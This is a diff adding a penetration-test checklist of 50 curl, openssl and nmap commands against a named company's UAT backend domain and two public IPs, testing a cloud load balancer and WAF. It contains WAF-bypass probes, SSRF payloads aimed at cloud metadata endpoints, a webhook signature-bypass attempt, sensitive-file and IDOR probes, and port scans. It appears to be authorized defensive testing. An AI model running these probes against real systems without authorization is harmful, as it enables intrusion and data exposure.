@@ -1,0 +1,341 @@
+====================================================================
+GCP EXTERNAL LB & CLOUD ARMOR PENTEST — 50 VERIFIED COMMANDS
+Directory: pentest/
+IP East:    34.182.242.181
+IP Central: 136.119.237.234
+Domain:     uat-gcp-backend.humana.com
+Paths:      /health, /webhook, /IVR/cxas-ocs-ivr-cr
+====================================================================
+
+SETUP
+-----
+mkdir -p pentest
+
+
+--------------------------------------------------------------------
+PHASE 1: DIRECT IP — NO APP URL (CERT / BANNER / LB ERROR CHECK)
+--------------------------------------------------------------------
+
+# 01. Direct East IP HTTPS (No Host Header)
+curl -sk -i https://34.182.242.181/ | tee pentest/01_ip_east_direct_root.txt
+# EXPECTED (Protected): 404 default LB error ya SSL mismatch. App route nahi khula.
+# NOT EXPECTED (Vuln): 200 OK app content, internal stack trace, ya directory listing.
+
+# 02. Direct Central IP HTTPS (No Host Header)
+curl -sk -i https://136.119.237.234/ | tee pentest/02_ip_central_direct_root.txt
+# EXPECTED: 404 / default LB error.
+# NOT EXPECTED: 200 OK app content.
+
+# 03. Direct East IP HTTP port 80
+curl -s -i http://34.182.242.181/ | tee pentest/03_ip_east_http.txt
+# EXPECTED: 301/302 redirect to HTTPS, ya 404/403.
+# NOT EXPECTED: 200 OK plaintext app data.
+
+# 04. Direct Central IP HTTP port 80
+curl -s -i http://136.119.237.234/ | tee pentest/04_ip_central_http.txt
+# EXPECTED: Redirect/blocked.
+# NOT EXPECTED: Plaintext data leak.
+
+# 05. East IP TLS Certificate & SAN extract
+echo | openssl s_client -connect 34.182.242.181:443 2>/dev/null | openssl x509 -noout -subject -issuer -dates -ext subjectAltName | tee pentest/05_ip_east_cert.txt
+# EXPECTED: GCP default cert (*.googleusercontent.com / Google Trust Services) ya valid humana cert. Minor Info leak.
+# NOT EXPECTED: Wildcard exposing multiple internal domains (*.humana.internal, *.corp.humana.com) — Medium leak.
+
+# 06. Central IP TLS Certificate & SAN extract
+echo | openssl s_client -connect 136.119.237.234:443 2>/dev/null | openssl x509 -noout -subject -issuer -dates -ext subjectAltName | tee pentest/06_ip_central_cert.txt
+# EXPECTED: Same GCP default/valid cert.
+# NOT EXPECTED: Internal SAN entries / stale internal hostnames.
+
+# 07. East IP with Host Header — Root
+curl -sk -i https://34.182.242.181/ -H "Host: uat-gcp-backend.humana.com" | tee pentest/07_ip_east_host_root.txt
+# EXPECTED: 403 Forbidden (Cloud Armor) ya 404.
+# NOT EXPECTED: 200 OK app root, ya 500 stack trace.
+
+# 08. Central IP with Host Header — Root
+curl -sk -i https://136.119.237.234/ -H "Host: uat-gcp-backend.humana.com" | tee pentest/08_ip_central_host_root.txt
+# EXPECTED: 403 / 404.
+# NOT EXPECTED: 200 OK app data.
+
+# 09. East IP HTTP headers via Host Header
+curl -skI https://34.182.242.181/health -H "Host: uat-gcp-backend.humana.com" | tee pentest/09_ip_east_headers.txt
+# EXPECTED: Server: Google Frontend, Via, 403/404.
+# NOT EXPECTED: X-Powered-By, X-Backend-Server, Set-Cookie session leak.
+
+# 10. Central IP HTTP headers
+curl -skI https://136.119.237.234/health -H "Host: uat-gcp-backend.humana.com" | tee pentest/10_ip_central_headers.txt
+# EXPECTED: Same protected headers.
+# NOT EXPECTED: Internal server/backend leak.
+
+
+--------------------------------------------------------------------
+PHASE 2: DIRECT IP + APP URL/PATH (WITH SNI --resolve)
+--------------------------------------------------------------------
+
+# 11. East IP — /health via SNI + Host
+curl -sk -i --resolve uat-gcp-backend.humana.com:443:34.182.242.181 https://uat-gcp-backend.humana.com/health | tee pentest/11_east_health.txt
+# EXPECTED: 403 Cloud Armor block.
+# NOT EXPECTED: 200 OK health JSON with DB version, env vars, internal IPs.
+
+# 12. East IP — /webhook GET via SNI
+curl -sk -i --resolve uat-gcp-backend.humana.com:443:34.182.242.181 https://uat-gcp-backend.humana.com/webhook | tee pentest/12_east_webhook_get.txt
+# EXPECTED: 403 ya 405.
+# NOT EXPECTED: 200 OK with webhook details.
+
+# 13. East IP — /IVR/cxas-ocs-ivr-cr GET via SNI
+curl -sk -i --resolve uat-gcp-backend.humana.com:443:34.182.242.181 https://uat-gcp-backend.humana.com/IVR/cxas-ocs-ivr-cr | tee pentest/13_east_ivr.txt
+# EXPECTED: 403 Cloud Armor.
+# NOT EXPECTED: 200 OK IVR response, caller data.
+
+# 14. Central IP — /health via SNI
+curl -sk -i --resolve uat-gcp-backend.humana.com:443:136.119.237.234 https://uat-gcp-backend.humana.com/health | tee pentest/14_central_health.txt
+# EXPECTED: 403.
+# NOT EXPECTED: 200 health details.
+
+# 15. Central IP — /webhook GET via SNI
+curl -sk -i --resolve uat-gcp-backend.humana.com:443:136.119.237.234 https://uat-gcp-backend.humana.com/webhook | tee pentest/15_central_webhook_get.txt
+# EXPECTED: 403 / 405.
+# NOT EXPECTED: 200 webhook info.
+
+# 16. Central IP — /IVR/cxas-ocs-ivr-cr GET via SNI
+curl -sk -i --resolve uat-gcp-backend.humana.com:443:136.119.237.234 https://uat-gcp-backend.humana.com/IVR/cxas-ocs-ivr-cr | tee pentest/16_central_ivr.txt
+# EXPECTED: 403.
+# NOT EXPECTED: 200 IVR data.
+
+# 17. East IP — POST /webhook empty JSON
+curl -sk -i --resolve uat-gcp-backend.humana.com:443:34.182.242.181 -X POST https://uat-gcp-backend.humana.com/webhook -H "Content-Type: application/json" -d '{}' | tee pentest/17_east_webhook_post.txt
+# EXPECTED: 403 Cloud Armor.
+# NOT EXPECTED: 200/400/500 backend response — backend reachability / WAF bypass.
+
+# 18. Central IP — POST /webhook empty JSON
+curl -sk -i --resolve uat-gcp-backend.humana.com:443:136.119.237.234 -X POST https://uat-gcp-backend.humana.com/webhook -H "Content-Type: application/json" -d '{}' | tee pentest/18_central_webhook_post.txt
+# EXPECTED: 403.
+# NOT EXPECTED: 200/400/500 backend processing.
+
+
+--------------------------------------------------------------------
+PHASE 3: CLOUD ARMOR 403 PAGE & LEAK ANALYSIS
+--------------------------------------------------------------------
+
+# 19. East 403 body string dump
+curl -sk --resolve uat-gcp-backend.humana.com:443:34.182.242.181 https://uat-gcp-backend.humana.com/health | strings | tee pentest/19_east_403_strings.txt
+# EXPECTED: Generic "Forbidden" / Access Denied.
+# NOT EXPECTED: GCP Project ID, project number, backend service name, internal trace/stack trace.
+
+# 20. Central 403 body string dump
+curl -sk --resolve uat-gcp-backend.humana.com:443:136.119.237.234 https://uat-gcp-backend.humana.com/health | strings | tee pentest/20_central_403_strings.txt
+# EXPECTED: Generic block message.
+# NOT EXPECTED: Internal identifiers/project info.
+
+# 21. East Server/Via/Google headers
+curl -skI --resolve uat-gcp-backend.humana.com:443:34.182.242.181 https://uat-gcp-backend.humana.com/health | grep -iE "server|via|google|gcp|armor|location" | tee pentest/21_east_server_headers.txt
+# EXPECTED: Server: Google Frontend, Via: 1.1 google.
+# NOT EXPECTED: nginx/custom build version, X-Internal-Host, backend IP in Location.
+
+# 22. East — HTTP/1.0 downgrade
+curl -skI --http1.0 --resolve uat-gcp-backend.humana.com:443:34.182.242.181 https://uat-gcp-backend.humana.com/health | tee pentest/22_east_http10.txt
+# EXPECTED: Same 403.
+# NOT EXPECTED: 200 OK / different backend page.
+
+# 23. East — HTTP/2 test
+curl -skI --http2 --resolve uat-gcp-backend.humana.com:443:34.182.242.181 https://uat-gcp-backend.humana.com/health | tee pentest/23_east_http2.txt
+# EXPECTED: 403 same.
+# NOT EXPECTED: HTTP/2 specific 200/500 bypass.
+
+# 24. East — Trusted Header Spoofing
+curl -skI --resolve uat-gcp-backend.humana.com:443:34.182.242.181 https://uat-gcp-backend.humana.com/health \
+  -H "X-Forwarded-For: 127.0.0.1" \
+  -H "X-Real-IP: 127.0.0.1" \
+  -H "True-Client-IP: 127.0.0.1" \
+  -H "Akamai-Client-IP: 127.0.0.1" | tee pentest/24_east_header_spoof.txt
+# EXPECTED: 403.
+# NOT EXPECTED: 200 OK / backend response (CRITICAL WAF bypass).
+
+# 25. Central — Trusted Header Spoofing
+curl -skI --resolve uat-gcp-backend.humana.com:443:136.119.237.234 https://uat-gcp-backend.humana.com/health \
+  -H "X-Forwarded-For: 127.0.0.1" \
+  -H "X-Real-IP: 127.0.0.1" \
+  -H "True-Client-IP: 127.0.0.1" \
+  -H "Akamai-Client-IP: 127.0.0.1" | tee pentest/25_central_header_spoof.txt
+# EXPECTED: 403.
+# NOT EXPECTED: 200 / backend data (CRITICAL bypass).
+
+
+--------------------------------------------------------------------
+PHASE 4: WAF / ROUTING BYPASS PROBES
+--------------------------------------------------------------------
+
+# 26. East — Path normalization & encoding bypass
+for p in "//health" "/./health" "/%2e/health" "/health%20" "/health%00" "/IVR//cxas-ocs-ivr-cr" "/IVR/./cxas-ocs-ivr-cr"; do
+  echo -n "$p : "
+  curl -sk -o /dev/null -w "%{http_code} %{size_download}\n" --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com$p"
+done | tee pentest/26_east_path_bypass.txt
+# EXPECTED: Sab par 403 ya 404.
+# NOT EXPECTED: 200 OK ya bada response — normalization bypass (HIGH/CRITICAL).
+
+# 27. East — Header URL rewrite bypass
+for h in "X-Original-URL: /health" "X-Rewrite-URL: /health" "X-Forwarded-Host: localhost" "X-Forwarded-Prefix: /health"; do
+  echo "=== $h ==="
+  curl -skI --resolve uat-gcp-backend.humana.com:443:34.182.242.181 https://uat-gcp-backend.humana.com/ -H "$h"
+done | tee pentest/27_east_header_rewrite.txt
+# EXPECTED: 403 / 404.
+# NOT EXPECTED: 200 OK / 500 backend error — routing bypass.
+
+# 28. East — HTTP Method enumeration
+for m in GET POST PUT DELETE OPTIONS TRACE PATCH; do
+  echo -n "$m: "
+  curl -sk -X $m -o /dev/null -w "%{http_code} %{size_download}\n" --resolve uat-gcp-backend.humana.com:443:34.182.242.181 https://uat-gcp-backend.humana.com/health
+done | tee pentest/28_east_methods.txt
+# EXPECTED: Sab 403 (OPTIONS 200 acceptable if CORS preflight).
+# NOT EXPECTED: PUT/DELETE/PATCH par 200/500.
+
+# 29. Direct IP — Host header variation
+for h in "uat-gcp-backend.humana.com" "localhost" "127.0.0.1" "internal.humana.com" "uat-gcp-backend.humana.com:443"; do
+  echo "=== Host: $h ==="
+  curl -skI https://34.182.242.181/health -H "Host: $h" | head -n 5
+done | tee pentest/29_direct_ip_host_variants.txt
+# EXPECTED: Sab par 403/404.
+# NOT EXPECTED: localhost/internal par 200 OK — Host routing bypass.
+
+# 30. Direct East IP — port exposure
+nmap -Pn -sT -p 80,443,8080,8443,8000,9000 --reason 34.182.242.181 -oN pentest/30_east_ports.txt
+# EXPECTED: 80,443 open. Baaki closed/filtered.
+# NOT EXPECTED: 8080/8443/9000 open with admin interface.
+
+# 31. Direct Central IP — port exposure
+nmap -Pn -sT -p 80,443,8080,8443,8000,9000 --reason 136.119.237.234 -oN pentest/31_central_ports.txt
+# EXPECTED: 80,443 only.
+# NOT EXPECTED: Extra open ports/debug services.
+
+
+--------------------------------------------------------------------
+PHASE 5: APP LOGIC & EXPOSURE TESTING (VIA DOMAIN/PATH)
+--------------------------------------------------------------------
+
+# 32. Sensitive files / API docs / actuator leak
+for f in .env config.json swagger.json openapi.json api-docs actuator/health actuator/env actuator/metrics .git/HEAD backup.zip; do
+  echo -n "/$f : "
+  curl -sk -o /dev/null -w "%{http_code} %{size_download}\n" "https://uat-gcp-backend.humana.com/$f"
+done | tee pentest/32_app_exposed_files.txt
+# EXPECTED: Sab 403/404.
+# NOT EXPECTED: 200 OK .env/config/swagger — critical leak.
+
+# 33. /health Verbose/Debug params
+for q in "?verbose=true" "?debug=1" "?full=1" "?env=1" "?metrics=true"; do
+  echo "=== /health$q ==="
+  curl -sk "https://uat-gcp-backend.humana.com/health$q" | head -c 500; echo
+done | tee pentest/33_health_verbose.txt
+# EXPECTED: 403 same across params.
+# NOT EXPECTED: 200 with DB status, env vars, build info, internal hosts.
+
+# 34. /webhook dummy signature bypass
+curl -sk -X POST -i "https://uat-gcp-backend.humana.com/webhook" -H "Content-Type: application/json" -H "X-Signature: dummy" -d '{"event":"test"}' | tee pentest/34_webhook_dummy_sig.txt
+# EXPECTED: 403 Cloud Armor ya 401/403 app signature check.
+# NOT EXPECTED: 200/202 accepted — auth/signature bypass (CRITICAL).
+
+# 35. /webhook SSRF probe
+for u in "http://127.0.0.1" "http://169.254.169.254/latest/meta-data/" "http://metadata.google.internal/computeMetadata/v1/"; do
+  echo "=== URL: $u ==="
+  curl -sk -X POST -i "https://uat-gcp-backend.humana.com/webhook" -H "Content-Type: application/json" -d "{\"url\":\"$u\",\"callback_url\":\"$u\",\"endpoint\":\"$u\"}"
+done | tee pentest/35_webhook_ssrf.txt
+# EXPECTED: 403 / 400 / 401.
+# NOT EXPECTED: 200 with metadata JSON ya time delay — SSRF (CRITICAL).
+
+# 36. /IVR/cxas-ocs-ivr-cr unauthenticated GET
+curl -sk -i "https://uat-gcp-backend.humana.com/IVR/cxas-ocs-ivr-cr" | tee pentest/36_ivr_noauth.txt
+# EXPECTED: 403 / 401 / 405.
+# NOT EXPECTED: 200 with IVR config/caller data/API keys.
+
+# 37. /IVR parameter injection / IDOR
+for q in "?caller=1234567890" "?ani=1234567890" "?callId=1" "?id=1"; do
+  echo "=== $q ==="
+  curl -sk -i "https://uat-gcp-backend.humana.com/IVR/cxas-ocs-ivr-cr$q" | head -c 800; echo
+done | tee pentest/37_ivr_params.txt
+# EXPECTED: 403 / 401 across params.
+# NOT EXPECTED: 200 with caller data/IDOR, DB error stack trace.
+
+
+--------------------------------------------------------------------
+PHASE 6: DNS, INFRA & RATE LIMIT
+--------------------------------------------------------------------
+
+# 38. DNS / CNAME / WHOIS validation
+dig uat-gcp-backend.humana.com A +short > pentest/38_dns_cname.txt
+dig uat-gcp-backend.humana.com CNAME +short >> pentest/38_dns_cname.txt
+whois 34.182.242.181 | grep -iE "orgname|netname|country" >> pentest/38_dns_cname.txt
+whois 136.119.237.234 | grep -iE "orgname|netname|country" >> pentest/38_dns_cname.txt
+# EXPECTED: A record Akamai edge par; WHOIS Google LLC.
+# NOT EXPECTED: Domain directly resolving to 34.182.242.181 / 136.119.237.234 (HIGH WAF bypass).
+
+# 39. East IP rate limit behavior (10 rapid hits)
+for i in $(seq 1 10); do
+  echo -n "East: "
+  curl -sk --resolve uat-gcp-backend.humana.com:443:34.182.242.181 -o /dev/null -w "%{http_code} %{time_total}\n" https://uat-gcp-backend.humana.com/health
+done | tee pentest/39_east_ratelimit.txt
+# EXPECTED: Sab 403 consistent; 429 agar rate limit.
+# NOT EXPECTED: 200 OK kabhi bhi, ya 500 backend crash.
+
+# 40. Final Consolidation Report (Part 1)
+{
+  echo "=== DIRECT IP CERTS & BANNERS ==="; cat pentest/01_ip_east_direct_root.txt pentest/02_ip_central_direct_root.txt pentest/05_ip_east_cert.txt pentest/06_ip_central_cert.txt
+  echo "=== DIRECT IP WITH HOST HEADER ==="; cat pentest/07_ip_east_host_root.txt pentest/08_ip_central_host_root.txt pentest/09_ip_east_headers.txt pentest/10_ip_central_headers.txt
+  echo "=== SNI + HOST PATH TESTS ==="; cat pentest/11_east_health.txt pentest/12_east_webhook_get.txt pentest/13_east_ivr.txt pentest/14_central_health.txt pentest/15_central_webhook_get.txt pentest/16_central_ivr.txt
+  echo "=== CLOUD ARMOR BYPASS ATTEMPTS ==="; cat pentest/21_east_server_headers.txt pentest/24_east_header_spoof.txt pentest/26_east_path_bypass.txt pentest/27_east_header_rewrite.txt pentest/29_direct_ip_host_variants.txt
+  echo "=== APP LOGIC VULNS ==="; cat pentest/32_app_exposed_files.txt pentest/33_health_verbose.txt pentest/34_webhook_dummy_sig.txt pentest/35_webhook_ssrf.txt pentest/36_ivr_noauth.txt pentest/37_ivr_params.txt
+} > pentest/FINAL_REPORT_FOR_SOUMALYA.txt
+# EXPECTED: Consolidation complete.
+# NOT EXPECTED: N/A.
+
+
+====================================================================
+PHASE 7: 10 EXTRA VERIFIED NMAP COMMANDS (41 to 50)
+====================================================================
+
+# 41. East IP — Top 100 TCP ports quick scan with service version
+nmap -Pn -sT --top-ports 100 -sV 34.182.242.181 -oN pentest/41_nmap_east_top100.txt
+# EXPECTED: Sirf 80, 443 (aur maybe GCP LB health ports) open. Baaki filtered/closed.
+# NOT EXPECTED: Unknown high ports open (RDP 3389, SMB 445, DB 3306/5432, Redis 6379) — HIGH exposure.
+
+# 42. Central IP — Top 100 TCP ports quick scan with service version
+nmap -Pn -sT --top-ports 100 -sV 136.119.237.234 -oN pentest/42_nmap_central_top100.txt
+# EXPECTED: Sirf 80, 443 open.
+# NOT EXPECTED: Extra admin/db ports open.
+
+# 43. East IP — HTTP headers & methods script check via Nmap (port 80,443)
+nmap -Pn -sT -p 80,443 --script http-headers,http-methods 34.182.242.181 -oN pentest/43_nmap_east_http_scripts.txt
+# EXPECTED: Server: Google Frontend / ESF; 403/404; Allow: GET/HEAD/OPTIONS.
+# NOT EXPECTED: TRACE/PUT allowed ya internal backend headers.
+
+# 44. Central IP — HTTP headers & methods script check
+nmap -Pn -sT -p 80,443 --script http-headers,http-methods 136.119.237.234 -oN pentest/44_nmap_central_http_scripts.txt
+# EXPECTED: Same protected output.
+# NOT EXPECTED: Unsafe methods / internal header leak.
+
+# 45. East IP — SSL/TLS cert & cipher enum
+nmap -Pn -sT -p 443 --script ssl-cert,ssl-enum-ciphers 34.182.242.181 -oN pentest/45_nmap_east_ssl.txt
+# EXPECTED: Valid TLS 1.2/1.3, GCP cert; weak ciphers disabled.
+# NOT EXPECTED: SSLv3/TLS 1.0/1.1 enabled, RC4/weak ciphers, expired/internal cert.
+
+# 46. Central IP — SSL/TLS cert & cipher enum
+nmap -Pn -sT -p 443 --script ssl-cert,ssl-enum-ciphers 136.119.237.234 -oN pentest/46_nmap_central_ssl.txt
+# EXPECTED: Same strong TLS config.
+# NOT EXPECTED: Weak protocol/cipher support.
+
+# 47. Domain — HTTP title & headers via Nmap (using Akamai edge path)
+nmap -Pn -sT -p 443 --script http-headers,http-title,ssl-cert uat-gcp-backend.humana.com -oN pentest/47_nmap_domain_http.txt
+# EXPECTED: Akamai/WAF response (403 ya block page), valid humana cert.
+# NOT EXPECTED: 200 OK app page directly exposed without WAF, ya server banner leak.
+
+# 48. East IP — Firewall / filtered state detection via ACK scan
+nmap -Pn -sA -p 80,443,8080,8443,22,3389 34.182.242.181 -oN pentest/48_nmap_east_ackfw.txt
+# EXPECTED: State "filtered" ya "unfiltered" consistent with GCP firewall. No unfiltered admin ports.
+# NOT EXPECTED: "unfiltered" on 22/3389/8080 — firewall misconfig.
+
+# 49. Central IP — Firewall / filtered state detection via ACK scan
+nmap -Pn -sA -p 80,443,8080,8443,22,3389 136.119.237.234 -oN pentest/49_nmap_central_ackfw.txt
+# EXPECTED: Same filtered/unfiltered state.
+# NOT EXPECTED: Unfiltered extra ports.
+
+# 50. Both IPs — Reverse DNS / PTR & service banner via Nmap (no ping)
+nmap -Pn -sT -p 80,443 -sV --version-light -oN pentest/50_nmap_both_banner.txt 34.182.242.181 136.119.237.234
+# EXPECTED: 80/443 open with "Google Frontend" / "gws" or generic LB banner; PTR maybe googleusercontent.
+# NOT EXPECTED: Direct origin server banner (nginx/apache/tomcat with version) ya internal hostname in PTR.
